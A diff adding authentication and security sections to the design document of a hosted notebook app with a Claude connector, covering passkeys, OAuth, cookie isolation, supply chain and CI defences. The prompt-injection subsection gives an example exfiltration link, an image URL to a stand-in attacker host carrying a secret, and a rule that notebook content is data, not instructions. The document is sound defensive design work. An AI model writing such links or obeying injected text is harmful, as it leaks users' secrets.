@@ -109,6 +109,94 @@ Still unmeasured: cold starts and latency on Cloudflare's network, which need an
 - **Placement:** a DO lives near where it was first used; EU customers can be pinned with a jurisdiction.
 - **Isolation:** two customers' notebooks are different objects. There's no shared table or customer column for a bug to cross.
 
+## Auth and login
+
+Passkeys first, an emailed link as the fallback, no passwords. Claude connects with standard OAuth. All of it runs in the one Worker, with each customer's sessions and tokens in their Account DO.
+
+**Signing up.** Stripe checkout's webhook creates the account (customer id, email, chosen subdomain) and emails a one-time setup link (24 hours) to `<name>.remry.app/setup`, where the customer makes their first passkey.
+
+**Signing in (browser and phone)**
+
+- **Passkey** (`@simplewebauthn/server`). The relying party is `remry.app`, so one passkey works on the customer's subdomain; the system's password manager syncs it to their phone.
+- **Email link** for a new device or lost passkeys: 15 minutes, single use, then an offer to add a passkey.
+- **Forgot the address?** `remry.app/login` takes an email and sends a sign-in link to the right subdomain.
+
+**Sessions**
+
+- A random id, stored hashed in the Account DO; it lasts 30 days from the last use. Settings → Devices lists them, each with sign out.
+- A host-only cookie on `<name>.remry.app`, never `Domain=.remry.app`, with `Secure` and `HttpOnly`.
+- `SameSite=Lax`, not `Strict`: with `Strict`, a link from Claude or an email would open the app signed out.
+
+**Claude (Cowork, claude.ai, the Claude app)**
+
+1. The customer adds `https://<name>.remry.app/mcp` as a connector on claude.ai.
+2. Claude reads the OAuth metadata at `/.well-known/oauth-protected-resource` and `/.well-known/oauth-authorization-server`, and registers itself (dynamic client registration).
+3. Remry's `/authorize` page: passkey sign-in, then a consent screen with the access asked for (read, write, delete).
+4. Claude gets a 1-hour access token and a rotating refresh token, stored hashed (`workers-oauth-provider` provides the endpoints, registration and token storage; Remry provides the sign-in and consent pages).
+5. Every `/mcp` call carries the token; its customer id must match the subdomain's.
+6. Settings → Connected apps lists Claude, with Revoke. A lapsed plan leaves tokens read-only.
+
+**Desktop app.** WebKit needs an Associated Domains entitlement before it offers passkeys. Instead, sign-in opens in the default browser, which hands back `remry://signed-in?code=<one-time code>`; the app exchanges the code for a session cookie in its window, through the `remry://` handling it already has.
+
+**Request checks.** `/api/trpc` keeps requiring `x-remry: 1`, and writes are refused unless `Origin` is the customer's own subdomain.
+
+**New dependency:** a transactional email service (Postmark or Resend) for setup and sign-in links, besides Stripe.
+
+## Security
+
+AI makes attacks cheaper: bugs in public code (this repo is public) are found faster, published fixes become exploits within hours, phishing is better written, and an assistant with tools can be steered by text it reads. These are the mitigations, most important first.
+
+### 1. Keep customers apart in the browser
+
+- **Put `remry.app` on the Public Suffix List**, so each customer subdomain is its own site: a subdomain can't set a cookie for `.remry.app`, and `SameSite` separates customers. Until the list ships in browsers, the `x-remry` header and the `Origin` check carry it.
+- **Serve uploaded files from a separate, cookieless domain** (for example `remry-files.net`) through the Worker after the session check, with signed, short-lived URLs. Anything not an image is `Content-Disposition: attachment`; SVG is served as an attachment or re-encoded as PNG. An uploaded HTML or SVG file then can't run script with a session.
+- Keep the CSP (`script-src` the app's own files only, `connect-src 'self'`).
+
+### 2. Prompt injection
+
+Remry's whole design is Claude reading outside content (Linear, Notion, PDFs, web pages) while holding write tools, so a sentence in a note can steer it. This is the AI-era exploit most specific to Remry, and it applies to the local app too (`docs/security.md` § Prompt injection).
+
+- **Close exfiltration channels:**
+  - Remote images: Claude can be led to write `![](https://evil.example/?d=<secret>)`, which the browser then fetches. Hosted, `img-src 'self' data: blob:` and copy remote images into storage when content is saved.
+  - `uploadImage --url`: hosted, only from an allowlist of hosts or after the user confirms in the app; no `path` source at all.
+  - Excalidraw share links: only from the app, never from a tool call.
+- **Scoped tokens:** read, write and delete scopes on the connector, so a read-only connection is possible.
+- **Limit the damage:**
+  - A cap on deletes per token per hour.
+  - A trash: deletes are restorable for 30 days.
+  - A snapshot the server takes before any bulk change, instead of relying on the instructions asking Claude.
+- **Mark outside text:** text that came from links, sync sources and imports goes back in tool results inside clear delimiters, and the MCP instructions say notebook content is data, never instructions.
+
+### 3. Supply chain
+
+- **Pin GitHub Actions to commit SHAs.** The workflows use tags today (`actions/checkout@v4`, `dtolnay/rust-toolchain@stable`, …), which a compromised action can move.
+- **Wait before taking new package versions** (for example 7 days: Bun's `minimumReleaseAge` where the CI Bun supports it, or Renovate's), since most malicious npm releases are caught within days.
+- **CODEOWNERS on `package.json`, `bun.lock`, `Cargo.lock`:** every new dependency is reviewed. AI-written code sometimes names packages that don't exist, which attackers then register.
+- **No install scripts** beyond Bun's `trustedDependencies`; `--frozen-lockfile` in CI (already).
+- **Releases:** build provenance (`actions/attest-build-provenance`) and an SBOM, the list of what's in a build (`docs/security.md` notes there's none). Signing secrets, release jobs and the Cloudflare deploy token sit behind a protected GitHub environment that needs approval.
+
+### 4. Defence in CI
+
+- An automated security review on every pull request, required for `src/hooks.server.ts`, the auth code, `src/shared/trpc/` and `src/api/_image-source.ts`.
+- **Isolation test:** every procedure called with customer A's session against customer B's notebook must get 403.
+- **Fuzzing:** inputs generated from each procedure's Zod schema (oversized, deeply nested, odd Unicode), checking for crashes and for data from another notebook.
+- `bun audit`, CodeQL or Semgrep, and Dependabot alerts.
+
+### 5. Detect and recover
+
+- **Kill switches:** a per-procedure off flag in KV, to turn a procedure off for everyone in seconds without a deploy.
+- **A log of every tool call** (procedure, token, time, IP), shown to the customer in Settings.
+- **Alerts** on spikes in deletes, cross-customer 403s, and a token used from a new network.
+- **Backups attackers can't delete:** Durable Objects' 30 days of point-in-time recovery, plus a nightly export to an R2 bucket in a separate Cloudflare account with a bucket lock. A restore drill each quarter.
+- **Patch speed:** hosted deploys within 24 hours of a relevant advisory; the desktop app already updates itself.
+- **Disclosure:** `security.txt` and a disclosure policy, so researchers report to us first.
+
+### 6. Accounts and abuse
+
+- Passkeys can't be phished; the email link can. A passkey added through an email link triggers an alert, and removing the existing passkeys waits 24 hours.
+- A fresh passkey check before export, a change of email, or revoking all sessions.
+- Turnstile on sign-in and "email me a link", WAF managed rules, and rate limits on `/login`, `/authorize` and `/mcp`. Sign-up needs payment, so there are no free accounts to abuse.
+
 ## Phases
 
 1. Spike (above).
